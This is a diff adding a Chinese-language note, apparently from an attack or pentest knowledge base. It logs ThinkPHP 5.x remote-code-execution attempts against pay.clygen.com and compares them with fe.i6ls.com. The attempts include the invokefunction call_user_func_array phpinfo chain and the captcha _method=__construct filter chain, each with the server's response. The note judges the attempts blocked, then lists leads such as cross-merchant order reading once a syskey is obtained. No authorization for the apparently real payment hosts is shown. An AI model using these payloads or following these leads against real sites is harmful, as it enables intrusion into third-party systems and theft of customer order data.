@@ -1,0 +1,31 @@
+# pay.clygen.com：TP5.x ?s= 反射链阴性（独立判定）
+
+## 0. 为什么单独判
+kb#28199 的阴性只来自 fe.i6ls.com（另一部署、PHP8、module 白名单）。本任务反复实证「同族部署的鉴权/路由覆盖各自独立、不能互推」，故 pay 必须自己判。
+
+## 1. 结论
+| 请求 | 结果 |
+|---|---|
+| GET /index.php | 200 / 47B / md5 1fd8f41… / `<script>window.location.href="/user/";</script>` / 新 PHPSESSID |
+| GET /index.php?zzq_probe=1 | 200 / 47B / **同 md5** / 换新 PHPSESSID |
+| GET /index.php?s=/index/index | 200 / 47B / 同 md5 / **无 Set-Cookie** |
+| GET /index.php?s=/user/auth/login | 200 / **35B** / md5 797f3bcd / `{"code":404,"msg":"page not found"}` / application/json |
+| GET /index.php?s=/admin/auth/login | 同上 35B / 同 md5 |
+| GET s=/index/%5Cthink%5Capp/invokefunction&function=call_user_func_array&vars[0]=phpinfo&vars[1][]=1 | 200 / 35B / 同 md5 |
+| GET s=index/%5Cthink%5CContainer/invokefunction&…vars[0]=md5&vars[1][]=zzq | 200 / 35B / 同 md5（**无 dcfdde90…**） |
+| POST s=captcha  _method=__construct&filter[]=phpinfo&method=get&get[]=1 | 200 / 35B / 同 md5 |
+
+⇒ `?s=` 兼容分发确实是活的（payload 进了 TP 应用层路由），但 `\think\app` / `\think\Container` / `captcha _method=__construct` 三条链被 module 名白名单（形状同 fe 的 `^[A-Za-z](\w)*$`）统一拒掉。**未命中**。
+
+## 2. 与 fe.i6ls.com 的部署差异（不要把判据互套）
+- fe 有两层 404：2020B 外层兜底（缺 XRW 命中）与 35B 应用层 `{"code":404,"msg":"page not found"}`。
+- **pay 上没有 2020B 那一层**：8 发全程（含带/不带 XRW 的形态）从未出现 2020B，35B 就是「进应用层后被路由拒」的唯一判据。
+- pay 的 `/index.php` 是纯跳转壳（47B），`?s=` 以数组/带 `?` 形态传入时连原生 Set-Cookie 都不下发 —— 别把 Set-Cookie 消失当阳性信号。
+
+## 3. 收口
+pay 与 fe 的 TP5.x invokefunction/captcha _method 反射面已**各自独立判定为不可用**，该 N-day 面整族关闭。未主张漏洞成立。
+
+## 4. 留给他人的线索
+- 真实业务面在 path 路由 `/user/<module>/<action>`、`/admin/<module>/<action>`，那里才是 pay 与 fe 的分叉点。
+- pay 的 TP 版本仍未确证（三探针均不吐调试页）；`/api.php` 数组参数 500 页那条在 fe 成立、在 pay **未测**。
+- `/api.php` act=order 的 SYS_KEY 签名契约完好（fact 117409），只缺 syskey，拿到即可跨商户读单。
